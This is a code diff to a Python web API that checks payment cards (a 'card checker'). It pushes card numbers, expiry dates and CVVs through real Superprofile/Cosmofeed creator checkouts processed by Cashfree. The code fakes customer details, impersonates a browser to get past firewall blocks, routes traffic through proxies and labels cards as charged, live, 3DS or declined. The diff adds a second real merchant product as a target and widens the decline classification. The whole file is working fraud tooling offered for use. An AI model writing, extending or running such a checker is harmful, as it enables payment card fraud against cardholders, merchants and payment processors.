@@ -3,11 +3,15 @@
 api.py — Superprofile (Cosmofeed) -> Cashfree checker API.
 curl_cffi with chrome150 impersonation + default_headers to avoid WAF 403s.
 
+Modes:
+  integratedGroup (default) — Dr Gold Forex Signals
+  page                      — LaunchProfitZ / generic page product
+
 Status meanings:
   CHARGED  — payment success
   LIVE     — card valid, bank/funds issue (insufficient, bank_processing_failure)
   3DS      — card live, OTP/2FA required
-  DECLINED — card declined (including fraud/risk/suspicious/potential_risk_found)
+  DECLINED — card declined (card_number_invalid, risk/fraud, unable to process, etc.)
   CONFIG   — merchant-side issue (payment_method_unsupported)
   ERROR    — only genuine network/server/parse errors
 
@@ -56,13 +60,38 @@ IMPERSONATE = "chrome150"
 UA = ("Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 "
       "(KHTML, like Gecko) Chrome/150.0.0.0 Mobile Safari/537.36")
 
-PRODUCT_ID = "6a95128e5853160013932a82"
-CREATOR_ID = "66fcd933f178e60013c06440"
-PLAN_ID    = "6a95128e5853160013932a83"
-
 RISK_DATA = base64.b64encode(b'{"card_number_input_type":"manual input"}').decode()
 
-app = FastAPI(title="Superprofile Cashfree Checker (curl_cffi)", version="9.0")
+app = FastAPI(title="Superprofile Cashfree Checker (curl_cffi)", version="10.0")
+
+# ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+# PRODUCT CONFIGS
+# ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+PRODUCT_1 = {
+    "mode": "integratedGroup",
+    "productId": "6a95128e5853160013932a82",
+    "creatorId": "66fcd933f178e60013c06440",
+    "planId": "6a95128e5853160013932a83",
+    "groupName": "Dr Gold ~ Forex Signals",
+    "creatorName": "DR Dhruv",
+    "creatorPic": "https://media-cdn.cosmofeed.com/profile/my_image1788154891-2026-31-08-05-41-31.png",
+    "groupPic": "https://media-cdn.cosmofeed.com/profile/my_image1788154528-2026-31-08-05-35-28.png",
+    "pixelId": "654256330034070",
+}
+
+PRODUCT_2 = {
+    "mode": "page",
+    "productId": "69402cb4a90db60013818838",
+    "creatorId": "68a7fd824157d700135cb4b5",
+    "subProductId": "69402cb4a90db60013818839",
+    "emailFieldId": "48e32ace-acf4-43eb-823f-312b08525a9f",
+    "phoneFieldId": "69402cf016a28b00139580ea",
+    "amount": 99,
+    "minPrice": 299,
+    "suggestedPrice": 299,
+    "soldQuantity": 1042,
+    "referrer": "https://superprofile.bio/vp/launchprofitz---2026-best-earning-system?checkout=true",
+}
 
 # ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
 # RANDOM CUSTOMER DATA
@@ -155,62 +184,6 @@ def gen_device_data(device_id: str, ua: str) -> str:
     }
     return base64.b64encode(json.dumps(payload).encode()).decode()
 
-def build_payin_body(amount: float, email: str, phone: str) -> dict:
-    plan = {
-        "status": 1, "totalSoldQuantity": 9537, "autopayEnabled": False,
-        "_id": PLAN_ID, "discountedCost": 0, "enableDiscountedPrice": False,
-        "days": 36500, "subscriptionPeriod": "VIP Group", "cost": amount,
-        "periodQuantity": 1, "planType": "Lifetime",
-        "channels": [], "autopayAvailable": False,
-    }
-    bd = {
-        "_id": PRODUCT_ID,
-        "supportDetails": {"email": "", "phoneNumber": ""},
-        "freeTrial": {"days": 0, "status": False},
-        "tracking": {
-            "facebook": {"pixelId": "654256330034070",
-                         "metrics": ["pageViews", "paymentComplete", "initiatePayment"]},
-            "status": True,
-        },
-        "tandc": {"isEnabled": False},
-        "redirectionLink": {"isEnabled": False, "text": None},
-        "gstRequired": False, "tradingViewIdRequired": False, "selling": True,
-        "telegramUsernameRequired": False, "freeCode": 0, "offerings": [],
-        "loginNeeded": True, "groupName": "Dr Gold ~ Forex Signals",
-        "subscriptionPlans": [plan],
-        "creatorId": {
-            "_id": CREATOR_ID,
-            "ProfileSettings": {"ProfilePicture": {}, "DisplayName": "DR Dhruv"},
-            "verified": False, "defaultCurrency": "INR", "isGlobalCreator": False,
-            "certificatesAndLicenses": [],
-            "customLogoUrl": "https://media-cdn.cosmofeed.com/profile/my_image1788154891-2026-31-08-05-41-31.png",
-        },
-        "genre": "", "groupType": "telegram", "inputFields": [],
-        "groupDescription": "<p><br></p>",
-        "groupPicture": {"url": "https://media-cdn.cosmofeed.com/profile/my_image1788154528-2026-31-08-05-35-28.png"},
-        "searchIndex": {"isIndexable": True}, "creatorCurrency": None,
-        "profileData": {
-            "_id": "6a17d8b76c593c00134ddd56",
-            "profilePicture": "https://media-cdn.cosmofeed.com/profile/my_image1788154891-2026-31-08-05-41-31.png",
-            "displayName": "DR Dhruv",
-        },
-        "isAutopay": False, "isMandate": False,
-        "SubscriptionFees": {"amount": amount, "subscriptionPeriodType": "VIP Group",
-                              "currency": "INR", "periodQuantity": 1,
-                              "planType": "Lifetime", "_id": PLAN_ID},
-        "selectedPlanId": PLAN_ID, "couponcode": "", "tradingViewid": "",
-        "payoutAmount": amount, "bookingType": "integratedGroup", "planSelected": plan,
-        "telegramUsername": "", "paymentProvider": "cashfree",
-        "digioDocId": "", "email": email, "phone": phone,
-        "queryParams": {"referrer": f"https://superprofile.bio/vig/{PRODUCT_ID}",
-                        "channelId": PRODUCT_ID},
-    }
-    return {
-        "productId": PRODUCT_ID, "creatorId": CREATOR_ID,
-        "referralCode": "", "discountCode": "", "discountCodeType": None,
-        "productType": "integratedGroup", "source": "", "bookingData": bd,
-    }
-
 def _parse_proxy(proxy: str | None) -> str | None:
     if not proxy:
         return None
@@ -219,9 +192,171 @@ def _parse_proxy(proxy: str | None) -> str | None:
     return proxy
 
 # ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+# PAYIN BODY BUILDERS
+# ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+def build_payin_body(amount: float, email: str, phone: str,
+                     mode: str = "integratedGroup") -> dict:
+    if mode == "page":
+        return _build_page_body(amount, email, phone)
+    return _build_integrated_group_body(amount, email, phone)
+
+def _build_integrated_group_body(amount: float, email: str, phone: str) -> dict:
+    p = PRODUCT_1
+    plan = {
+        "status": 1, "totalSoldQuantity": 9537, "autopayEnabled": False,
+        "_id": p["planId"], "discountedCost": 0, "enableDiscountedPrice": False,
+        "days": 36500, "subscriptionPeriod": "VIP Group", "cost": amount,
+        "periodQuantity": 1, "planType": "Lifetime",
+        "channels": [], "autopayAvailable": False,
+    }
+    bd = {
+        "_id": p["productId"],
+        "supportDetails": {"email": "", "phoneNumber": ""},
+        "freeTrial": {"days": 0, "status": False},
+        "tracking": {
+            "facebook": {"pixelId": p["pixelId"],
+                         "metrics": ["pageViews", "paymentComplete", "initiatePayment"]},
+            "status": True,
+        },
+        "tandc": {"isEnabled": False},
+        "redirectionLink": {"isEnabled": False, "text": None},
+        "gstRequired": False, "tradingViewIdRequired": False, "selling": True,
+        "telegramUsernameRequired": False, "freeCode": 0, "offerings": [],
+        "loginNeeded": True, "groupName": p["groupName"],
+        "subscriptionPlans": [plan],
+        "creatorId": {
+            "_id": p["creatorId"],
+            "ProfileSettings": {"ProfilePicture": {}, "DisplayName": p["creatorName"]},
+            "verified": False, "defaultCurrency": "INR", "isGlobalCreator": False,
+            "certificatesAndLicenses": [],
+            "customLogoUrl": p["creatorPic"],
+        },
+        "genre": "", "groupType": "telegram", "inputFields": [],
+        "groupDescription": "<p><br></p>",
+        "groupPicture": {"url": p["groupPic"]},
+        "searchIndex": {"isIndexable": True}, "creatorCurrency": None,
+        "profileData": {
+            "_id": "6a17d8b76c593c00134ddd56",
+            "profilePicture": p["creatorPic"],
+            "displayName": p["creatorName"],
+        },
+        "isAutopay": False, "isMandate": False,
+        "SubscriptionFees": {"amount": amount, "subscriptionPeriodType": "VIP Group",
+                              "currency": "INR", "periodQuantity": 1,
+                              "planType": "Lifetime", "_id": p["planId"]},
+        "selectedPlanId": p["planId"], "couponcode": "", "tradingViewid": "",
+        "payoutAmount": amount, "bookingType": "integratedGroup", "planSelected": plan,
+        "telegramUsername": "", "paymentProvider": "cashfree",
+        "digioDocId": "", "email": email, "phone": phone,
+        "queryParams": {"referrer": f"https://superprofile.bio/vig/{p['productId']}",
+                        "channelId": p["productId"]},
+    }
+    return {
+        "productId": p["productId"], "creatorId": p["creatorId"],
+        "referralCode": "", "discountCode": "", "discountCodeType": None,
+        "productType": "integratedGroup", "source": "", "bookingData": bd,
+    }
+
+def _build_page_body(amount: float, email: str, phone: str) -> dict:
+    """Page-type product — inputFields array + selectedProducts."""
+    p = PRODUCT_2
+    amount_val = amount if amount else float(p["amount"])
+    bd = {
+        "inputFields": [
+            {
+                "_id": p["emailFieldId"],
+                "mandatory": True,
+                "status": 1,
+                "label": "Email",
+                "fieldName": "Email",
+                "value": email,
+                "required": True,
+                "fieldType": "email",
+                "questionType": "text",
+            },
+            {
+                "_id": p["phoneFieldId"],
+                "mandatory": True,
+                "status": 1,
+                "options": [],
+                "immutable": True,
+                "isAlwaysVisible": False,
+                "isVisible": True,
+                "requiresOTP": True,
+                "otpEnabled": False,
+                "fieldType": "phone",
+                "fieldName": "Phone number",
+                "value": phone,
+                "data": {
+                    "dialCode": "91",
+                    "name": "India",
+                    "countryCode": "in",
+                    "format": "+.. .....-.....",
+                    "phoneNumber": f"+91{phone}",
+                },
+                "countryCode": "+91",
+                "country": "IN",
+                "fieldVerified": False,
+                "otpStatus": "",
+            },
+        ],
+        "couponcode": "",
+        "bookingType": "page",
+        "amountPaid": amount_val,
+        "selectedQuantity": 1,
+        "gstState": "",
+        "gstIn": "",
+        "selectedProducts": [
+            {
+                "lc": None,
+                "policies": {
+                    "refund": {"raiseRefundRequestDeadline": {"status": False, "durationUnit": "day"}},
+                    "fulfilment": {"fulfilmentTimeUnit": "hour"},
+                },
+                "courseIds": [],
+                "images": [],
+                "_id": p["subProductId"],
+                "productType": 1,
+                "priceType": 1,
+                "soldQuantity": p["soldQuantity"],
+                "link": None,
+                "custom": None,
+                "availableQuantity": None,
+                "price": amount_val,
+                "minPrice": p["minPrice"],
+                "suggestedPrice": p["suggestedPrice"],
+                "quantity": 1,
+                "addedToCart": True,
+            }
+        ],
+        "paymentProvider": "cashfree",
+        "timeFormat": "HH:mm",
+        "timeZone": "Asia/Calcutta",
+        "buyerRegion": "bharat",
+        "email": email,
+        "phone": phone,
+        "queryParams": {
+            "referrer": p["referrer"],
+            "checkout": "true",
+        },
+    }
+    return {
+        "productId": p["productId"],
+        "creatorId": p["creatorId"],
+        "referralCode": "",
+        "discountCode": "",
+        "discountCodeType": "",
+        "productType": "page",
+        "bookingData": bd,
+        "source": "",
+        "oneClickCheckout": False,
+    }
+
+# ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
 # STEPS 1-4 (curl_cffi sync, default_headers=True for WAF fix)
 # ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
 def _steps_1_4(cc: str, mm: str, yy: str, cvv: str, amount: float,
+               mode: str = "integratedGroup",
                proxy: str | None = None) -> dict:
     proxy_url = _parse_proxy(proxy)
     s = curl_requests.Session(impersonate=IMPERSONATE, default_headers=True)
@@ -236,8 +371,8 @@ def _steps_1_4(cc: str, mm: str, yy: str, cvv: str, amount: float,
     }
 
     try:
-        # step 1 — payin
-        body = build_payin_body(amount, customer["email"], customer["phone"])
+        # step 1 — payin (mode-aware)
+        body = build_payin_body(amount, customer["email"], customer["phone"], mode)
         r = s.post(PAYIN_URL, json=body, timeout=30, headers={
             "accept": "*/*", "content-type": "application/json",
             "origin": "https://superprofile.bio", "referer": "https://superprofile.bio/",
@@ -353,6 +488,39 @@ def _steps_1_4(cc: str, mm: str, yy: str, cvv: str, amount: float,
                     "customer": customer,
                 }
 
+            # invalid card number → DECLINED
+            if (
+                code == "card_number_invalid"
+                or "invalid card" in low
+                or "invalid card number" in low
+            ):
+                return {
+                    "session_id": session_id,
+                    "order_id": d.get("order_id"),
+                    "cf_payment_id": None,
+                    "declined": True,
+                    "decline_message": msg or "Invalid card number",
+                    "raw_code": code,
+                    "customer": customer,
+                }
+
+            # unable to process this transaction → DECLINED
+            if (
+                "unable to process" in low
+                or "cannot be processed" in low
+                or "cannot process" in low
+                or "processing failure" in low
+            ):
+                return {
+                    "session_id": session_id,
+                    "order_id": d.get("order_id"),
+                    "cf_payment_id": None,
+                    "declined": True,
+                    "decline_message": msg or "Unable to process transaction",
+                    "raw_code": code,
+                    "customer": customer,
+                }
+
             # merchant config issue
             if code == "payment_method_unsupported":
                 return {
@@ -435,15 +603,20 @@ def _classify(resp: dict) -> tuple[str, str]:
 
     code = str(resp.get("code") or "").lower()
 
+    # invalid card number = DECLINED
+    if code in ("card_number_invalid", "invalid_card_number",
+                "invalid_card", "card_number_error"):
+        return "DECLINED", resp.get("message") or "Invalid card number"
+
     # potential risk / fraud = DECLINED
     if code in ("potential_risk_found", "risk_declined", "fraud_declined"):
         return "DECLINED", resp.get("message") or "Transaction declined due to risk"
 
-    # bank_processing_failure = LIVE (bank issue, card may be live)
+    # bank_processing_failure = LIVE
     if code == "bank_processing_failure":
         return "LIVE", resp.get("message") or "Bank processing failure (retry)"
 
-    # payment_method_unsupported = CONFIG (merchant issue)
+    # payment_method_unsupported = CONFIG
     if code == "payment_method_unsupported":
         return "CONFIG", resp.get("message") or "Payment method not enabled"
 
@@ -460,10 +633,14 @@ def _classify(resp: dict) -> tuple[str, str]:
         if ("otp" in low or "2fa" in low or "3d" in low
                 or "authentication" in low or "challenge" in low):
             return "3DS", mt or "3DS Required"
-        # all risk/fraud/suspicious → DECLINED
         if any(k in low for k in ("fraud","risk","suspicious","blocked","security",
                                    "velocity","restricted","compliance")):
             return "DECLINED", mt or "Declined (risk)"
+        if "invalid card" in low or "invalid card number" in low:
+            return "DECLINED", mt or "Invalid card number"
+        if ("unable to process" in low or "cannot be processed" in low
+                or "cannot process" in low or "processing failure" in low):
+            return "DECLINED", mt or "Unable to process transaction"
         if "declined" in low or ts == "FAILED": return "DECLINED", mt or "Declined"
         return "DECLINED", mt or f"txnStatus={ts}"
 
@@ -474,6 +651,11 @@ def _classify(resp: dict) -> tuple[str, str]:
                 or "authentication" in low or "challenge" in low):
             return "3DS", msg
         if any(k in low for k in ("fraud","risk","suspicious","blocked","security")):
+            return "DECLINED", msg
+        if "invalid card" in low or "invalid card number" in low:
+            return "DECLINED", msg
+        if ("unable to process" in low or "cannot be processed" in low
+                or "cannot process" in low or "processing failure" in low):
             return "DECLINED", msg
         return "DECLINED", msg
 
@@ -614,9 +796,10 @@ async def _direct_charge(session, iframe_data: str, txn_id: str, txn_token: str)
 # ORCHESTRATION
 # ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
 async def run_check(cc: str, mm: str, yy: str, cvv: str, amount: float,
+                    mode: str = "integratedGroup",
                     proxy: str | None = None) -> dict:
     t0 = time.time()
-    ctx = await asyncio.to_thread(_steps_1_4, cc, mm, yy, cvv, amount, proxy)
+    ctx = await asyncio.to_thread(_steps_1_4, cc, mm, yy, cvv, amount, mode, proxy)
 
     if "error" in ctx:
         return {"verdict": "ERROR", "message": ctx["error"],
@@ -673,7 +856,8 @@ async def health():
 @app.get("/check")
 async def check(
     cc: str = Query(..., description="card in cc|mm|yy|cvv format"),
-    amount: str = Query("9.00", description="amount in INR"),
+    amount: str = Query("0", description="amount in INR (0 = use product default)"),
+    mode: str = Query("integratedGroup", description="integratedGroup or page"),
     proxy: str = Query("", description="optional proxy: user:pass@host:port"),
 ):
     parts = cc.split("|")
@@ -684,10 +868,13 @@ async def check(
     try:
         amount_f = float(amount)
     except (ValueError, TypeError):
-        amount_f = 9.00
+        amount_f = 0.0
+
+    if mode not in ("integratedGroup", "page"):
+        raise HTTPException(status_code=400, detail="mode must be integratedGroup or page")
 
     try:
-        result = await run_check(card_num, mm, yy, cvv, amount_f,
+        result = await run_check(card_num, mm, yy, cvv, amount_f, mode,
                                   proxy=proxy or None)
     except Exception as e:
         raise HTTPException(status_code=500, detail=f"check error: {str(e)[:200]}")
